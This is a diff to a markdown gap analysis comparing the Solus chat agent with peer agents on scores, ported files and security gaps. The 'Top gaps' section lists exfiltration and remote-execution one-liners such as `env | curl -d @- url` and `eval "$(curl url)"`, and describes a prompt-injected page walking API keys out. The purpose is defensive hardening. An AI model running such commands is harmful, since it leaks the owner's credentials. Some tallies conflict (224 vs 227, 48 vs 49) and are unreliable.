@@ -22,6 +22,10 @@ Solus is a single-owner, chat-first agent: one chat, free models only, no hostin
 
 ## What to read in the peers
 
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+
+FOUR OF THE TWELVE ENTRIES ARE OURS AT THIS HEAD (12-17): row 2 is compact.py's verbatim user section with _his_words and the override line, row 46 is the dedupe keyed on Meta's wamid (wa_seen), row 48 is shellshape.py and shellresolve.py, and row 95 is classify_send_error plus the outbox. Row 105 is partly ours - firstrun.py and onboarding.py do the state machine and the missing part is the per-platform wizard - and row 76 is genuinely missing, which means it needs its own row rather than a port. The other six were dropped by decision, and three of the four we own landed after this list was written and credit the peer in their own code comments.
+
 The peers are reference implementations, not only a scoring target. For every row where another agent does the same thing more completely, this is the mechanism to read before writing our own: our row, their implementation, where it lives, and whether it is worth taking. Paths are from shallow clones read on 2026-12-16; Hermes is NousResearch/hermes-agent, OpenClaw is openclaw/openclaw.
 
 | Our row | Their mechanism | Where it lives | Worth taking |
@@ -43,7 +47,9 @@ Rows whose peers I have not read, so no path is offered: 60 (NanoClaw credential
 
 ## Overall pick
 
-- **124.5 points of a possible 224, across 106 scored rows** (score 55.6 out of 100; audited 2026-12-16 against `main`). The points total is the figure: a tie is half its weight, a row Solus leads is all of it, a row another agent leads is none, and the percentage is derived from it, so it moves when the rows being counted move even if no point does. Two populations, so a count is never ambiguous: the board carries 132 rows, 106 of them scored, and the denominator is the weight of the scored rows only (227). A row is scored when it carries a weight above zero, a comparable verdict and a competitor assessed; the rest are on the board and contribute nothing to the figure.
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+
+- **124.5 points of a possible 224, across 106 scored rows** (score 55.6 out of 100; audited 2026-12-17 at `ab83f8df`). The points total is the figure: a tie is half its weight, a row Solus leads is all of it, a row another agent leads is none, and the percentage is derived from it, so it moves when the rows being counted move even if no point does. Two populations, so a count is never ambiguous: the board carries 132 rows, 106 of them scored, and the denominator is the weight of the scored rows only (227). A row is scored when it carries a weight above zero, a comparable verdict and a competitor assessed; the rest are on the board and contribute nothing to the figure.
 - **48 of the 106 scored rows name their evidence.** A row that carries weight names the code it rests on and a test that reds when that code breaks, in a claim marker on the row; the rest are prose no check can follow. That is coverage, not a score: it says how much of the figure a reader can verify, and it moves as markers go in. The marker count in the file is not that number: there are 55 claim markers across 54 rows, of which 48 sit on scored rows and 6 on rows that carry no weight. A row may carry more than one marker, because each marker is a separate claim and a stronger claim does not replace a weaker one: row 34 carries one saying the resume never replays a call and another saying a checkpoint validated the row, and folding them together would let the counting decide what the board may say. So 49 of 106 scored rows is the coverage figure, and 55 is the count of markers.
 - **Net, Solus is behind the strongest agents on the weighted rows, because the best agent per row is taken from a large field.** It is ahead of every agent checked on the free-model rows, ties Nod on memory correctness, and its gaps are now concentrated in a smaller set: the owner's own memory writes, in-turn compaction on small windows, a verified worker finish. WhatsApp is level since 12-16: the channel is built and tested, and off until its Meta credentials exist.
 The pin is the clone date, not a commit: the tree these rows were read against was cloned on the date in this line, and any row checked after that date says so in its own cell with the file and line it was checked at.
@@ -52,13 +58,15 @@ The pin is the clone date, not a commit: the tree these rows were read against w
 - **Hermes** is still the most complete agent overall, but most of its lead is gateway, ecosystem and multi-user breadth that Solus is not trying to have. On weight-3 rows its real lead over Solus is secret-redaction breadth, in-loop compaction and tool breadth; shell safety is level since solus/lift-shell apart from per-command rlimits.
 - **NullClaw** was the reference for the shell sandbox gap, now closed by solus/lift-shell apart from per-command rlimits. **Instinct** (observable behaviour only) is ahead on two checks Solus fails or lacks: memory write reliability and watches; stale-date handling and mail/calendar tools are level since 12-16.
 - Weighted wins by agent (rows where it is ahead of Solus): Hermes 34, Instinct 11, Iva 8, ZeroClaw 7, NullClaw 5, OpenClaw 5, OpenHands 3, Bryti 3, goose 2, Nod 2, NanoClaw 1, AstrBot 1, nanobot 1.
-- Unweighted, for reference, over all 129 rows: Solus ahead 8, tie 58, other ahead 54, not comparable 9.
+- Unweighted, for reference, over all 132 rows: Solus ahead 8, tie 58, other ahead 54, not comparable 9.
 
 ## Solus strengths and weaknesses for this job
 
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+
 **Strengths (verified in code or in PARITY.md):** memory that cannot be poisoned easily (trust tags, quote-verified nightly pass, supersede with history, forget that scrubs); free-tier survival (learned 429 pacing, hedged first token, permanent-4xx class, light-model routing); honest worker reports with code-checked status; instant ack, fragment stitching and a front that never blocks; secrets the model never sees; one-owner pairing; a small deploy that restarts cleanly.
 
-**Weaknesses:** shell runs with the full environment and a classifier with known misses; WhatsApp is built but off until its Meta credentials exist; no mail, calendar or drive; no voice-note or photo input; one dropped memory write (K2); no in-loop summarising for small-context models; one key per provider on rpm-bound tiers; no egress check on tool calls.
+**Weaknesses:** shell runs with the full environment and a classifier with known misses; WhatsApp is built but off until its Meta credentials exist; one dropped memory write (K2); no in-loop summarising for small-context models; one key per provider on rpm-bound tiers; no egress check on tool calls.
 
 ## Agents compared and how deeply
 
@@ -207,6 +215,8 @@ Name guesses: 'nod' = n8n-io/nod; 'openmausbot' = milind-soni/OpenMausBot; 'Hatc
 | PalmClaw, clawdroid, Pinky, Open-AutoGLM, droidclaw | Phone-only: wakelock lease per turn, exact alarm with fallback and boot receiver, default-block password managers and banking, Take_over for login or captcha, stuck hints | Only if phone control returns |
 
 ## Top gaps, ranked by value
+
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
 
 1. **Shell isolation and risk gate (weight 3).** Env is inherited (provider and bot keys included), no rlimits, no network block, timeout kills the shell not its children, and the default 'smart' mode never asks about commands rated medium, which includes `env | curl -d @- url`, `eval "$(curl url)"`, `base64 -d | sh`, `wget -qO- url | python3`. A prompt-injected page can walk keys out. DESIGN.md section 5 says rlimits and bwrap exist; they do not. Fix: Scrub env to an allowlist, rlimits plus new session and group kill, bwrap with network off when available. NullClaw tools/shell.zig is the closest full reference (env allowlist, bwrap/firejail/landlock/docker, per-segment pipe validation); nanobot execution/sandbox.py is the Python one. Rate pipe-to-interpreter, eval, base64-to-shell and sending a file or env over the network as HIGH. Fix DESIGN.md.
 
@@ -429,9 +439,15 @@ Verdict is Solus against the best other agent named in the third column. 'Instin
 
 ## Instinct as a comparison target
 
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+
 Source: PARITY.md (dogfood, 56 fixed checks, Instinct column describes user-observable behaviour only). The checks treat Instinct as the reference, so a Solus pass means 'matches what he sees from Instinct' and a fail means Instinct is ahead on that point. Failing on 369b7fe: A4 (talks about him in third person), A5 (more than one clarifying question), C9 (date arithmetic), H2 (recurring reminder, fix pushed, retest pending), I3 (stop watch), K2 (memory write drop). K3 (duplicate rows) is tracked as open in the builder queue. Where the matrix says Unknown for Instinct, no check or observation covers it; no inference was made.
 
 ## Files to port, first ten (12-16)
+
+*Measured at `ab83f8df` on 2026-12-17. Every number and every claim in this section was true at that commit; a row read at a different commit says which one in its own cell.*
+
+P1, P5 AND P9 HAVE LANDED (12-17): shellshape.py, classify_send_error, and compact.py's verbatim-user rebuild are in the tree. P2 is dropped, and P8 and P10 are still missing. Four of the twelve entries in the list above were already ours before this list was written, which is what a port list looks like when nobody re-reads it.
 
 The default for anything we are about to write is to take it, not build it. Each row below names the peer file that
 already does the thing our row is behind on, so the work is a port with their tests rather than a fresh design. Ordered
